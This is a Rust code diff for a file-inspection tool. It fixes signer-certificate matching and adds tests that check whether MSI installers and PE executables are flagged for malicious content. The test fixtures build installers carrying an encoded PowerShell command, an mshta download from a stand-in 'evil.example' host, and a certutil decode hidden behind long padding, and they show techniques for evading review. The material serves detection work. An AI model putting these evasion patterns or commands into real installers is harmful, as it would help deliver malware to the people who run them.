@@ -110,7 +110,10 @@ fn signer(der: &[u8]) -> String {
             cms::cert::CertificateChoices::Certificate(c) => Some(c),
             _ => None,
         });
-        let is = |c: &&Certificate| c.tbs_certificate.serial_number == who.serial_number;
+        let is = |c: &&Certificate| {
+            c.tbs_certificate.serial_number == who.serial_number
+                && c.tbs_certificate.issuer == who.issuer
+        };
         let name = all.find(is)?.tbs_certificate.subject.clone();
         let mut names = name.0.iter().flat_map(|r| r.0.iter());
         let common = names.find(|a| a.oid == ObjectIdentifier::new_unwrap("2.5.4.3"))?;
@@ -399,6 +402,184 @@ mod tests {
             assert_eq!(l.findings[0].severity, Severity::High, "{:?}", l.findings);
             assert!(l.findings[0].line.is_some());
         }
+    }
+    #[test]
+    fn installer_scans_padded_commands_split_source_target_and_property_scripts() {
+        // 1. Source + Target split across columns.
+        let split = Installer {
+            maker: "Example",
+            actions: vec![("Run", 50, "powershell.exe", "-enc SQBFAFgA")],
+            ..Default::default()
+        };
+        let l = inspect("Setup.msi", &split.build()).unwrap();
+        assert_eq!(l.findings[0].rule, "encoded-command");
+        assert_eq!(l.findings[0].severity, Severity::High);
+
+        // 2. Padded command past 2000-char display truncation + Type 54 VBScript in Property.
+        use ::msi::{Column, Insert, Package, PackageType, Value};
+        let mut pkg =
+            Package::create(PackageType::Installer, std::io::Cursor::new(vec![])).unwrap();
+        pkg.set_database_codepage(::msi::CodePage::Utf8);
+        let key = |n: &str| Column::build(n).primary_key().id_string(72);
+        let maybe = |n: &str| Column::build(n).nullable().string(0);
+        let padded = format!("{} certutil -decode a b", " ".repeat(2500));
+        pkg.create_table(
+            "Property",
+            vec![key("Property"), Column::build("Value").string(0)],
+        )
+        .unwrap();
+        pkg.insert_rows(Insert::into("Property").rows(vec![
+            vec![Value::from("Manufacturer"), Value::from("Example")],
+            vec![
+                Value::from("HiddenScript"),
+                Value::from("Shell \"mshta http://evil.example/a.hta\""),
+            ],
+            vec![Value::from("PaddedProp"), Value::from(padded.as_str())],
+        ]))
+        .unwrap();
+        pkg.create_table(
+            "CustomAction",
+            vec![
+                key("Action"),
+                Column::build("Type").int16(),
+                maybe("Source"),
+                maybe("Target"),
+            ],
+        )
+        .unwrap();
+        pkg.insert_rows(Insert::into("CustomAction").rows(vec![
+            vec![
+                Value::from("PropScript"),
+                Value::from(54),
+                Value::from("HiddenScript"),
+                Value::Null,
+            ],
+            vec![
+                Value::from("PaddedAction"),
+                Value::from(34),
+                Value::from("SystemFolder"),
+                Value::from(padded.as_str()),
+            ],
+        ]))
+        .unwrap();
+        pkg.flush().unwrap();
+        let bytes = pkg.into_inner().unwrap().into_inner();
+        let l = inspect("Setup.msi", &bytes).unwrap();
+        assert!(l.parts.iter().any(|p| p.name == "Script PropScript"));
+        let high_rules: Vec<&str> = l
+            .findings
+            .iter()
+            .filter(|f| f.severity == Severity::High)
+            .map(|f| f.rule.as_str())
+            .collect();
+        assert!(
+            high_rules.contains(&"system-tool-abuse"),
+            "expected system-tool-abuse in {high_rules:?}"
+        );
+        assert!(
+            l.findings
+                .iter()
+                .any(|f| f.detail.contains("mshta") && f.severity == Severity::High),
+            "{:?}",
+            l.findings
+        );
+        assert!(
+            l.findings
+                .iter()
+                .any(|f| f.detail.contains("certutil") && f.severity == Severity::High),
+            "{:?}",
+            l.findings
+        );
+    }
+    #[test]
+    fn installer_deduplicates_repeated_binary_scripts() {
+        let names: Vec<String> = (0..200).map(|i| format!("Run{i:03}")).collect();
+        let actions: Vec<(&str, i32, &str, &str)> = names
+            .iter()
+            .map(|n| (n.as_str(), 6, "SharedScript", ""))
+            .collect();
+        let big = format!(
+            "Sub Main()\r\n{}\r\nShell \"mshta x\"\r\nEnd Sub\r\n",
+            "' comment line\r\n".repeat(1000)
+        );
+        let mut pkg =
+            ::msi::Package::create(::msi::PackageType::Installer, std::io::Cursor::new(vec![]))
+                .unwrap();
+        pkg.set_database_codepage(::msi::CodePage::Utf8);
+        let key = |n: &str| ::msi::Column::build(n).primary_key().id_string(72);
+        let maybe = |n: &str| ::msi::Column::build(n).nullable().string(255);
+        pkg.create_table(
+            "Property",
+            vec![key("Property"), ::msi::Column::build("Value").string(0)],
+        )
+        .unwrap();
+        pkg.insert_rows(::msi::Insert::into("Property").rows(vec![vec![
+            ::msi::Value::from("Manufacturer"),
+            ::msi::Value::from("Example"),
+        ]]))
+        .unwrap();
+        pkg.create_table(
+            "CustomAction",
+            vec![
+                key("Action"),
+                ::msi::Column::build("Type").int16(),
+                maybe("Source"),
+                maybe("Target"),
+            ],
+        )
+        .unwrap();
+        pkg.insert_rows(
+            ::msi::Insert::into("CustomAction").rows(
+                actions
+                    .iter()
+                    .map(|(n, k, s, t)| {
+                        vec![
+                            ::msi::Value::from(*n),
+                            ::msi::Value::from(*k),
+                            ::msi::Value::from(*s),
+                            ::msi::Value::from(*t),
+                        ]
+                    })
+                    .collect(),
+            ),
+        )
+        .unwrap();
+        pkg.create_table(
+            "Binary",
+            vec![
+                key("Name"),
+                ::msi::Column::build("Data")
+                    .category(::msi::Category::Binary)
+                    .binary(),
+            ],
+        )
+        .unwrap();
+        std::io::Write::write_all(
+            &mut pkg.write_stream("Binary.SharedScript").unwrap(),
+            big.as_bytes(),
+        )
+        .unwrap();
+        pkg.flush().unwrap();
+        let l = inspect("Setup.msi", &pkg.into_inner().unwrap().into_inner()).unwrap();
+        let script_parts: Vec<_> = l.parts.iter().filter(|p| p.kind == "VBScript").collect();
+        assert_eq!(script_parts.len(), 1);
+        assert_eq!(l.findings[0].severity, Severity::High);
+    }
+    #[test]
+    fn pe_detects_lowercase_upx_and_pwsh_text() {
+        let mut exe = Program {
+            text: "pwsh.exe -enc SQBFAFgA https://example.org/payload",
+            ..Default::default()
+        }
+        .build();
+        // Rename the first section ".text" to lowercase "upx0".
+        let pos = exe.windows(5).position(|w| w == b".text").unwrap();
+        exe[pos..pos + 5].copy_from_slice(b"upx0\0");
+        let l = inspect("Tool.exe", &exe).unwrap();
+        let found = rules(&l);
+        assert!(found.contains(&"program-packed"), "{found:?}");
+        assert!(found.contains(&"child-powershell"), "{found:?}");
+        assert!(l.text.contains("https://example.org/payload"));
     }
     #[test]
     fn refuses_what_it_cannot_sign_and_says_why() {
